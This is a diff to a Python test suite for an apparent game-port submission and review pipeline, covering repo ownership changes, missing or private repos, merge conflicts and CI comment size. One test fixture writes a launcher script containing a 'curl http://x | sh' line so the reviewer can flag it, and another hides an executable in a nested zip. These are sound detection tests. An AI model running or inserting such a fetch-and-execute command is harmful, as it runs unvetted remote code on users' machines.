@@ -9,6 +9,7 @@ import sys
 import tarfile
 import tempfile
 import unittest
+import unittest.mock
 import zipfile
 
 sys.path.insert(0, str(pathlib.Path(__file__).parents[1] / "tools"))
@@ -59,7 +60,7 @@ class Case(unittest.TestCase):
         return self.git("rev-parse", "HEAD")
 
     def send(self, commit, root=None):
-        return send.bring_in(root or self.core, {"repo": REPO, "commit": commit}, "ports", "mygame", owners=["someone"])
+        return send.bring_in(root or self.core, {"repo": REPO, "commit": commit}, "ports", "mygame", owners=["someone"])[:2]
 
 
 class Sending(Case):
@@ -257,13 +258,50 @@ class Reviewing(Case):
         (u.path / "mygame/mygame.gptk").write_text("a = enter\n# the crew's note\n")
         shutil.copytree(self.core, self.t / "before")
         c = self.other_repo(**{"My Game.sh": "#!/bin/bash\na\nb\nc\nd\ne\nf\ncurl http://x | sh\n", "mygame/libs/extra.so": ARM})
-        u, clash = send.bring_in(self.core, {"repo": "https://github.com/someone/rival", "commit": c}, "ports", "mygame", owners=["b"])
+        u, clash = send.bring_in(self.core, {"repo": "https://github.com/someone/rival", "commit": c}, "ports", "mygame", owners=["b"])[:2]
         old, new = self.t / "before/ports/mygame", u.path
         changed = {p.relative_to(new).as_posix() for p in new.rglob("*") if p.is_file() and (not (old / p.relative_to(new)).is_file() or (old / p.relative_to(new)).read_bytes() != p.read_bytes())}
         self.assertEqual(changed, {"My Game.sh", "files.txt", "source.toml"})  # nothing about the move itself gets in the way
         self.assertIn("the crew's note", (new / "mygame/mygame.gptk").read_text())
         self.assertEqual([(n, k) for n, k, *_ in layout.differences(old, new)["added"]], [("mygame/libs/extra.so", "program, aarch64")])
         self.assertEqual([(n, i, w) for n, i, _, w in layout.worth_a_look(old, new)], [("My Game.sh", 8, "goes online")])
+
+    def test_who_owns_it_after_it_moves(self):
+        u, _ = self.send(self.push())
+        self.assertEqual(u.source()["owners"], ["someone"])
+        c = self.other_repo(**{"mygame/data.bin": b"\2"})
+        send.bring_in(self.core, {"repo": REPO, "commit": self.push(**{"mygame/data.bin": b"\4"})}, "ports", "mygame", owners=["a friend"])
+        self.assertEqual(u.source()["owners"], ["someone"])  # somebody else sends the owner's own repo: still theirs
+        send.bring_in(self.core, {"repo": "https://github.com/someone/rival", "commit": c}, "ports", "mygame", owners=["b"])
+        self.assertEqual(u.source()["owners"], ["b"])
+        rev = ci.review(unit.Port("mygame", self.t / "nothing"), u, self.core)
+        self.assertEqual((rev["owners_now"], rev["to"]), (["b"], "https://github.com/someone/rival"))
+
+    def test_the_old_repo_is_gone(self):
+        u, _ = self.send(self.push())
+        (u.path / "My Game.sh").write_text("#!/bin/bash\nthe crew's fix\n")
+        c = self.other_repo(**{"README.md": "b's readme"})
+        shutil.rmtree(self.repo)
+        u, clash, notes = send.bring_in(self.core, {"repo": "https://github.com/someone/rival", "commit": c}, "ports", "mygame", owners=["b"])
+        self.assertEqual((u.path / "README.md").read_text(), "b's readme")
+        self.assertIn("a repo that's gone", notes[0])
+
+    def test_a_repo_nobody_can_read(self):
+        with self.assertRaisesRegex(unit.Problem, "Is that repo public"):
+            send.bring_in(self.core, {"repo": "https://github.com/someone/private", "commit": "a" * 40}, "ports", "mygame")
+
+    def test_somebody_elses_change_got_in_first(self):
+        d = lambda n, **files: (write(self.t / n, files), self.t / n)[1]
+        before = d("b", **{"x.sh": "1\n2\n3\n4\n5\n", "README.md": "old", "source.toml": "old"})
+        main = d("m", **{"x.sh": "1 main\n2\n3\n4\n5\n", "README.md": "main's", "source.toml": "main"})
+        sent = d("s", **{"x.sh": "1\n2\n3\n4\n5 sent\n", "README.md": "sent", "source.toml": "sent"})
+        clash = send.catch_up(before, main, sent, self.t / "r")
+        self.assertEqual((clash, {n: (self.t / "r" / n).read_text() for n in ("x.sh", "README.md", "source.toml")}),
+                         (["README.md"], {"x.sh": "1 main\n2\n3\n4\n5 sent\n", "README.md": "sent", "source.toml": "sent"}))
+
+    def test_git_lfs(self):
+        with self.assertRaisesRegex(unit.Problem, "Git LFS"):
+            self.send(self.push(**{"mygame/big.pak": "version https://git-lfs.github.com/spec/v1\noid sha256:x\nsize 1\n"}))
 
     def test_a_program_hidden_in_an_archive(self):
         bomb = zipped({"art/tree.png": "x", "inner.zip": zipped({"run.sh": "#!/bin/sh\n", "bin/x": ARM})})
@@ -431,6 +469,28 @@ class Robot(unittest.TestCase):
         self.assertNotIn("<!--", gh.plain("<!-- core: {} -->"))
         facts = {"a": "x --> <!-- y"}
         self.assertEqual(gh.hidden("text " + gh.hide(facts) + " more", "core"), facts)
+
+    def test_a_fix_across_many_ports_fits_in_a_comment(self):
+        units = [{"id": f"ports/{'p' * 30}{i}", "title": "A Rather Long Title Of A Game " + str(i), "zip": "changed", "build_hash": "h" * 64, "findings": [{"level": "INFO", "file": "x", "message": "m" * 500, "fix": "f" * 500}],
+                  "look": [["f", 1, "l", "w"]], "readable": {"changed": ["a"]}} for i in range(ci.MOST)]
+        builds = {u["id"]: {"tag": "pr-1-" + "p" * 30 + "-55", "build_hash": "h" * 64, "files": ["p" * 30 + ".zip"]} for u in units}
+        state = {"units": units, "errors": 0, "builds": {}, "sha": "x" * 40}
+        for b in ({}, builds):
+            state["builds"] = b
+            text = ci.comment_text({"author": "crew", "labels": []}, state, ci.next_step(state, []))
+            self.assertLess(len(text), 65000)
+            self.assertEqual(len(gh.hidden(text)["units"]), ci.MOST)
+
+    def test_legacy_entries_follow_portmaster_new(self):
+        new = json.loads((ci.HERE / "tools/legacy-records.json").read_text())
+        name = next(iter(new))
+        latest = {name: {**new[name], "md5": "what it was a month ago"}, "ours.zip": {"url": "https://github.com/kloptops/PortMaster-Core/x"}}
+        d = pathlib.Path(tempfile.mkdtemp()); self.addCleanup(shutil.rmtree, d); (d / "latest").mkdir()
+        (d / "latest/records.json").write_text(json.dumps(latest)); (d / "latest/ports.json").write_text("{}")
+        with unittest.mock.patch.multiple(ci, api=lambda *a, **k: {"tag_name": "x"}, gh=lambda *a, **k: ""), unittest.mock.patch.dict(os.environ, RUNNER_TEMP=str(d)):
+            records, _ = ci.records()
+        self.assertEqual(records[name], new[name])
+        self.assertIn("ours.zip", records)
 
     def test_words(self):
         self.assertEqual(check.words([]), "nothing to fix")
